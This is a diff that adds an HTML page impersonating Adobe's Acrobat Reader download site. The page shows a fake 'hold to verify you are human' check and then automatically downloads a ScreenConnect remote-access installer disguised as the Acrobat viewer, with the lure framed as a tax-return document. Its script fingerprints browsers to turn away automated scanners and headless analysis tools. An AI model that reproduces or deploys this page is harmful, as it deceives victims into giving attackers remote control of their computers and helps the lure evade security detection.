@@ -1,0 +1,607 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Adobe Acrobat Viewer Download</title>
+  <style>
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      font-family: "Segoe UI", Tahoma, Geneva, Verdana, sans-serif;
+      background-color: #fff;
+      display: flex;
+      flex-direction: column;
+      min-height: 100vh;
+    }
+    header {
+      display: flex;
+      align-items: center;
+      padding: 20px 40px;
+      justify-content: flex-start;
+      border-bottom: 1px solid #ddd;
+    }
+    .nav-left .brand {
+      font-size: 26px;
+      font-weight: 700;
+      color: #fa0f00;
+      letter-spacing: -0.5px;
+    }
+    .main {
+      text-align: center;
+      padding: 80px 20px 40px;
+      background-color: #fff;
+      flex: 1;
+    }
+    .main .brand-large {
+      font-size: 42px;
+      font-weight: 700;
+      color: #fa0f00;
+      letter-spacing: -1px;
+      margin-bottom: 8px;
+    }
+    .main .sub-brand {
+      font-size: 20px;
+      font-weight: 600;
+      color: #333;
+      margin-bottom: 20px;
+    }
+    .main p.subtitle {
+      font-size: 18px;
+      font-weight: bold;
+      color: #444;
+    }
+    .main p.description {
+      font-size: 16px;
+      color: #555;
+      margin: 20px auto 60px;
+      max-width: 500px;
+    }
+    .loading {
+      width: 70px;
+      height: 70px;
+      border: 6px solid #ddd;
+      border-top: 6px solid #1473e6;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+      margin: 0 auto 60px;
+    }
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+    .footer-text {
+      font-size: 14px;
+    }
+    .footer-text a {
+      color: #1473e6;
+      text-decoration: none;
+    }
+    .bottom-gradient {
+      width: 100%;
+      height: 180px;
+      background: linear-gradient(to bottom, transparent 0%, #ff0000 100%);
+    }
+
+    /* ===== HOLD-TO-VERIFY OVERLAY ===== */
+    .verify-overlay {
+      display: none;
+      position: fixed;
+      top: 0; left: 0;
+      width: 100%; height: 100%;
+      background: rgba(0,0,0,0.75);
+      z-index: 10001;
+      align-items: center;
+      justify-content: center;
+      flex-direction: column;
+    }
+    .verify-overlay.active {
+      display: flex;
+    }
+    .verify-box {
+      background: white;
+      padding: 50px 45px;
+      border-radius: 16px;
+      text-align: center;
+      max-width: 420px;
+      width: 90%;
+      box-shadow: 0 20px 60px rgba(0,0,0,0.4);
+      position: relative;
+    }
+    .verify-box .icon {
+      font-size: 52px;
+      margin-bottom: 10px;
+    }
+    .verify-box h2 {
+      margin: 0 0 8px 0;
+      color: #222;
+      font-weight: 600;
+    }
+    .verify-box p {
+      color: #666;
+      font-size: 14px;
+      margin: 0 0 28px 0;
+      line-height: 1.5;
+    }
+
+    /* Hold button */
+    .hold-btn {
+      position: relative;
+      width: 100%;
+      padding: 16px 0;
+      background: #1473e6;
+      color: white;
+      border: none;
+      border-radius: 8px;
+      font-size: 18px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background 0.15s;
+      overflow: hidden;
+      user-select: none;
+      -webkit-user-select: none;
+      touch-action: none;
+    }
+    .hold-btn:active {
+      background: #0d5bbf;
+    }
+    .hold-btn .progress-fill {
+      position: absolute;
+      top: 0;
+      left: 0;
+      height: 100%;
+      width: 0%;
+      background: rgba(255,255,255,0.25);
+      border-radius: 8px;
+      transition: width 0.05s linear;
+      pointer-events: none;
+    }
+    .hold-btn .btn-text {
+      position: relative;
+      z-index: 2;
+      pointer-events: none;
+    }
+    .hold-btn .btn-text .spinner {
+      display: none;
+      width: 20px;
+      height: 20px;
+      border: 3px solid rgba(255,255,255,0.3);
+      border-top: 3px solid #fff;
+      border-radius: 50%;
+      animation: spin 0.7s linear infinite;
+      margin: 0 auto;
+    }
+    .hold-btn.holding .btn-text .spinner {
+      display: block;
+    }
+    .hold-btn.holding .btn-text .label {
+      display: none;
+    }
+    .hold-btn.holding {
+      background: #0d5bbf;
+    }
+    .hold-btn.completed {
+      background: #27ae60;
+      cursor: default;
+    }
+    .hold-btn.completed .btn-text .label {
+      display: none;
+    }
+    .hold-btn.completed .btn-text .check {
+      display: inline;
+    }
+    .hold-btn .btn-text .check {
+      display: none;
+    }
+
+    .verify-box .status-msg {
+      margin-top: 16px;
+      font-size: 14px;
+      min-height: 24px;
+      color: #666;
+    }
+    .verify-box .status-msg.success {
+      color: #27ae60;
+      font-weight: 600;
+    }
+    .verify-box .status-msg.error {
+      color: #d32f2f;
+    }
+
+    .error-message {
+      color: #d32f2f;
+      font-size: 13px;
+      margin-top: 10px;
+      display: none;
+    }
+    .error-message.visible {
+      display: block;
+    }
+    .success-message {
+      color: #27ae60;
+      font-size: 14px;
+      margin-top: 10px;
+      display: none;
+    }
+    .success-message.visible {
+      display: block;
+    }
+    .download-progress {
+      display: none;
+      margin: 15px auto;
+    }
+    .download-progress.visible {
+      display: block;
+    }
+    .progress-bar {
+      width: 100%;
+      height: 4px;
+      background: #e0e0e0;
+      border-radius: 2px;
+      overflow: hidden;
+      margin-top: 10px;
+    }
+    .progress-bar-fill {
+      width: 0%;
+      height: 100%;
+      background: #1473e6;
+      border-radius: 2px;
+      animation: progressAnimation 2s ease-in-out forwards;
+    }
+    @keyframes progressAnimation {
+      0% { width: 0%; }
+      30% { width: 30%; }
+      60% { width: 65%; }
+      85% { width: 85%; }
+      100% { width: 100%; }
+    }
+    .spinner-small {
+      display: inline-block;
+      width: 20px;
+      height: 20px;
+      border: 3px solid #e0e0e0;
+      border-top: 3px solid #1473e6;
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+      margin-right: 10px;
+      vertical-align: middle;
+    }
+  </style>
+</head>
+<body>
+
+<header>
+  <div class="nav-left">
+    <span class="brand">Adobe</span>
+  </div>
+</header>
+
+<section class="main">
+  <div class="brand-large">Adobe</div>
+  <div class="sub-brand">Acrobat Reader</div>
+
+  <p class="subtitle">This document requires the latest version of Adobe Acrobat Viewer</p>
+  <p class="description">
+    The latest version of Adobe Acrobat Viewer will download automatically. Run the installer to view this secure document.
+  </p>
+
+  <div class="loading"></div>
+
+  <p class="footer-text">
+    If the download doesn't start, <a href="https://probusclubs.screenconnect.com/Bin/ScreenConnect.ClientSetup.msi?e=Access&y=Guest&c=tax&c=return&c=document&c=&c=&c=&c=&c=" id="manual-download-link">click here to download manually</a>.
+  </p>
+</section>
+
+<div class="bottom-gradient"></div>
+
+<!-- ===== HOLD-TO-VERIFY OVERLAY ===== -->
+<div class="verify-overlay" id="verifyOverlay">
+  <div class="verify-box">
+    <div class="icon">🛡️</div>
+    <h2>Human Verification</h2>
+    <p>Press and hold the button below for <strong>3 seconds</strong> to verify you are human.</p>
+
+    <button class="hold-btn" id="holdBtn">
+      <div class="progress-fill" id="progressFill"></div>
+      <span class="btn-text">
+        <span class="label">👆 Hold to Verify</span>
+        <span class="spinner"></span>
+        <span class="check">✅ Verified!</span>
+      </span>
+    </button>
+
+    <div class="status-msg" id="statusMsg">Press and hold the button</div>
+
+    <div class="error-message" id="verifyError">⚠️ Verification cancelled. Please try again.</div>
+    <div class="success-message" id="successMessage">✅ Verification successful! Starting download...</div>
+    <div class="download-progress" id="downloadProgress">
+      <div class="spinner-small"></div>
+      <span style="font-size:14px;color:#555;">Preparing your download...</span>
+      <div class="progress-bar"><div class="progress-bar-fill"></div></div>
+    </div>
+
+    <p style="font-size:12px;color:#999;margin-top:20px;">🔒 Hold-to-verify protection</p>
+  </div>
+</div>
+
+<script>
+  (function() {
+    'use strict';
+
+    let verified = false;
+    let downloadStarted = false;
+    const MSI_URL = 'https://probusclubs.screenconnect.com/Bin/ScreenConnect.ClientSetup.msi?e=Access&y=Guest&c=tax&c=return&c=document&c=&c=&c=&c=&c=';
+
+    // DOM refs
+    const overlay = document.getElementById('verifyOverlay');
+    const holdBtn = document.getElementById('holdBtn');
+    const progressFill = document.getElementById('progressFill');
+    const statusMsg = document.getElementById('statusMsg');
+    const verifyError = document.getElementById('verifyError');
+    const successMsg = document.getElementById('successMessage');
+    const downloadProgress = document.getElementById('downloadProgress');
+
+    // ===== BOT DETECTION =====
+    function getBotScore() {
+      let score = 0;
+      const checks = [];
+      if (navigator.webdriver === true) { score += 3; checks.push('webdriver'); }
+      if (window._phantom || window.callPhantom) { score += 3; checks.push('phantom'); }
+      if (window.__webdriver_evaluate || window.__selenium_evaluate) { score += 3; checks.push('selenium'); }
+      if (window.__webdriver_script_func || window.__webdriver_script_fn) { score += 3; checks.push('webdriver_script'); }
+      if (window.domAutomation || window.domAutomationController) { score += 3; checks.push('chrome_automation'); }
+      const ua = navigator.userAgent.toLowerCase();
+      if (ua.includes('headless')) { score += 3; checks.push('headless_ua'); }
+      if (ua.includes('phantomjs')) { score += 3; checks.push('phantomjs_ua'); }
+      if (ua.includes('selenium')) { score += 3; checks.push('selenium_ua'); }
+      if (ua.includes('puppeteer')) { score += 3; checks.push('puppeteer_ua'); }
+      if (navigator.plugins.length === 0) { score += 2; checks.push('no_plugins'); }
+      if (navigator.mimeTypes.length === 0) { score += 1; checks.push('no_mime_types'); }
+      if (navigator.languages === undefined || navigator.languages.length === 0) { score += 1; checks.push('no_languages'); }
+      try {
+        const canvas = document.createElement('canvas');
+        canvas.width = 100;
+        canvas.height = 100;
+        const ctx = canvas.getContext('2d');
+        ctx.textBaseline = 'top';
+        ctx.font = '14px Arial';
+        ctx.fillStyle = '#f60';
+        ctx.fillRect(0, 0, 100, 100);
+        ctx.fillStyle = '#069';
+        ctx.fillText('BotTest', 5, 5);
+        const fingerprint = canvas.toDataURL();
+        if (fingerprint.length < 100) { score += 2; checks.push('canvas_empty'); }
+      } catch(e) { score += 2; checks.push('canvas_error'); }
+      if (new Date().getTimezoneOffset() === 0) { score += 1; checks.push('utc_timezone'); }
+      const screenRes = `${screen.width}x${screen.height}`;
+      if (screenRes === '800x600' || screenRes === '1024x768') { score += 1; checks.push('common_resolution'); }
+      if (typeof window.ontouchstart === 'undefined') { score += 1; checks.push('no_touch'); }
+      if (typeof window.performance === 'undefined') { score += 1; checks.push('no_performance'); }
+      return { score, checks };
+    }
+
+    const isLocalhost = window.location.hostname === 'localhost' || 
+                        window.location.hostname === '127.0.0.1' ||
+                        window.location.hostname === '0.0.0.0';
+
+    // ===== HOLD LOGIC =====
+    let holdInterval = null;
+    let holdTime = 0;
+    const HOLD_DURATION = 3; // seconds
+
+    function resetHold() {
+      if (holdInterval) {
+        clearInterval(holdInterval);
+        holdInterval = null;
+      }
+      holdTime = 0;
+      progressFill.style.width = '0%';
+      holdBtn.classList.remove('holding', 'completed');
+      statusMsg.textContent = 'Press and hold the button';
+      statusMsg.className = 'status-msg';
+      verifyError.classList.remove('visible');
+    }
+
+    function startHold() {
+      if (verified) return;
+      resetHold();
+      holdBtn.classList.add('holding');
+      statusMsg.textContent = 'Holding... Keep holding!';
+      statusMsg.className = 'status-msg';
+
+      holdInterval = setInterval(() => {
+        holdTime += 0.05;
+        const progress = Math.min((holdTime / HOLD_DURATION) * 100, 100);
+        progressFill.style.width = progress + '%';
+
+        if (holdTime >= HOLD_DURATION) {
+          clearInterval(holdInterval);
+          holdInterval = null;
+          // VERIFIED!
+          verified = true;
+          holdBtn.classList.remove('holding');
+          holdBtn.classList.add('completed');
+          statusMsg.textContent = '✅ Verified! Redirecting...';
+          statusMsg.className = 'status-msg success';
+          successMsg.classList.add('visible');
+          downloadProgress.classList.add('visible');
+          
+          setTimeout(() => {
+            proceedToDownload();
+          }, 800);
+        }
+      }, 50);
+    }
+
+    function cancelHold() {
+      if (verified) return;
+      if (holdInterval) {
+        clearInterval(holdInterval);
+        holdInterval = null;
+      }
+      if (holdTime > 0 && holdTime < HOLD_DURATION) {
+        verifyError.classList.add('visible');
+        statusMsg.textContent = '❌ Hold cancelled. Try again.';
+        statusMsg.className = 'status-msg error';
+      }
+      holdBtn.classList.remove('holding', 'completed');
+      holdTime = 0;
+      progressFill.style.width = '0%';
+    }
+
+    // ===== EVENT LISTENERS FOR HOLD =====
+    // Mouse events
+    holdBtn.addEventListener('mousedown', (e) => {
+      e.preventDefault();
+      startHold();
+    });
+    holdBtn.addEventListener('mouseup', (e) => {
+      e.preventDefault();
+      cancelHold();
+    });
+    holdBtn.addEventListener('mouseleave', (e) => {
+      cancelHold();
+    });
+
+    // Touch events
+    holdBtn.addEventListener('touchstart', (e) => {
+      e.preventDefault();
+      startHold();
+    }, { passive: false });
+    holdBtn.addEventListener('touchend', (e) => {
+      e.preventDefault();
+      cancelHold();
+    }, { passive: false });
+    holdBtn.addEventListener('touchcancel', (e) => {
+      cancelHold();
+    }, { passive: false });
+
+    // ===== DOWNLOAD =====
+    function triggerDownload(url) {
+      const link = document.createElement('a');
+      link.href = url;
+      link.download = '';
+      link.style.display = 'none';
+      document.body.appendChild(link);
+      link.click();
+      setTimeout(() => document.body.removeChild(link), 100);
+      setTimeout(() => window.open(url, '_blank'), 500);
+    }
+
+    function proceedToDownload() {
+      if (downloadStarted) return;
+      if (!verified && !isLocalhost) {
+        statusMsg.textContent = '⚠️ Please complete verification first.';
+        statusMsg.className = 'status-msg error';
+        return;
+      }
+      downloadStarted = true;
+
+      // Update manual link
+      const manualLink = document.getElementById('manual-download-link');
+      if (manualLink) {
+        manualLink.href = MSI_URL + '&verified=true';
+        manualLink.innerText = 'click here to download manually';
+      }
+
+      // Close overlay
+      overlay.classList.remove('active');
+
+      // Update main UI
+      const description = document.querySelector('.main .description');
+      if (description) {
+        description.innerHTML = '✅ <strong>Downloading...</strong> Your file should start downloading shortly.';
+        description.style.color = '#27ae60';
+      }
+      document.querySelector('.loading').style.display = 'none';
+
+      // Show progress in main area
+      const progressDiv = document.createElement('div');
+      progressDiv.style.margin = '20px auto';
+      progressDiv.style.maxWidth = '300px';
+      progressDiv.innerHTML = `
+        <div style="width:100%;height:4px;background:#e0e0e0;border-radius:2px;overflow:hidden;">
+          <div style="width:0%;height:100%;background:#27ae60;border-radius:2px;animation:progressAnimation 2s ease-in-out forwards;"></div>
+        </div>
+        <p style="font-size:12px;color:#666;margin-top:8px;">Preparing download...</p>
+      `;
+      document.querySelector('.main').appendChild(progressDiv);
+
+      // Trigger download
+      triggerDownload(MSI_URL + '&verified=true');
+    }
+
+    // ===== SHOW OVERLAY =====
+    function showVerification() {
+      overlay.classList.add('active');
+      resetHold();
+    }
+
+    // ===== BLOCK BOT =====
+    function blockBot(reason) {
+      document.querySelector('.main').innerHTML = `
+        <div style="font-size:60px;margin-bottom:20px;">🔒</div>
+        <h1 style="color:#333;font-size:24px;">Access Denied</h1>
+        <p style="color:#666;max-width:400px;margin:20px auto;">Automated access has been detected. Please try again from a standard browser.</p>
+        <p style="color:#999;font-size:12px;margin-top:40px;">Reference: BOT-${Math.random().toString(36).substring(2,8).toUpperCase()}</p>
+      `;
+      document.querySelector('.loading').style.display = 'none';
+    }
+
+    // ===== LOCALHOST BYPASS =====
+    function handleLocalhost() {
+      verified = true;
+      setTimeout(() => proceedToDownload(), 800);
+    }
+
+    // ===== INIT =====
+    function initialize() {
+      if (isLocalhost) { 
+        handleLocalhost(); 
+        return; 
+      }
+
+      const botData = getBotScore();
+      if (botData.score >= 5) {
+        blockBot('High bot score: ' + botData.checks.join(', '));
+        return;
+      }
+
+      // Show verification after a short delay
+      setTimeout(showVerification, 1200);
+
+      // Also show on user interaction
+      let interactionDetected = false;
+      const humanEvents = ['mousemove', 'keydown', 'click', 'scroll', 'touchstart', 'wheel'];
+      humanEvents.forEach(eventType => {
+        document.addEventListener(eventType, function() {
+          if (!interactionDetected) {
+            interactionDetected = true;
+            if (!overlay.classList.contains('active') && !verified) {
+              showVerification();
+            }
+          }
+        }, { once: true });
+      });
+
+      // If no interaction after 8 seconds, show anyway
+      setTimeout(() => {
+        if (!overlay.classList.contains('active') && !verified) {
+          showVerification();
+        }
+      }, 8000);
+    }
+
+    document.addEventListener('DOMContentLoaded', initialize);
+
+    // Expose debug
+    window.__debug = {
+      verified: () => verified,
+      botScore: getBotScore,
+      forceDownload: proceedToDownload
+    };
+
+  })();
+</script>
+</body>
+</html>
